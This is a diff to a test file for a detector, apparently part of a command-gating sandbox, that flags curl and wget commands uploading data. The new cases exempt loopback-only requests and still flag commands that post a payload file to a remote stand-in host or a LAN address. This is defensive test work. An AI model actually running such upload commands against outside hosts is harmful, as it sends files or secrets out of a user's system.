@@ -144,6 +144,20 @@ describe("P0-2a curl/wget upload detection", () => {
   ])("does not flag %s", (cmd) => {
     expect(checkNetworkUpload(cmd).upload).toBe(false);
   });
+
+  it.each([
+    "curl -sS -d '{\"id\":1}' http://127.0.0.1:8088/api",
+    "curl -d @payload.json http://localhost:3000/submit",
+    "curl --json '{}' http://[::1]:8080/run",
+    "wget --post-data 'x=1' http://127.0.0.1:9000/",
+  ])("does not treat loopback-only requests as exfiltration: %s", (cmd) => {
+    expect(checkNetworkUpload(cmd).upload).toBe(false);
+  });
+
+  it("still flags a request that targets a non-loopback host among multiple URLs", () => {
+    expect(checkNetworkUpload("curl -d @payload.json http://127.0.0.1:8080/ https://remote.example/").upload).toBe(true);
+    expect(checkNetworkUpload("curl -d @payload.json http://192.168.1.10/").upload).toBe(true);
+  });
 });
 
 describe("P0-2a sandboxed bash auto-allow carve-out", () => {
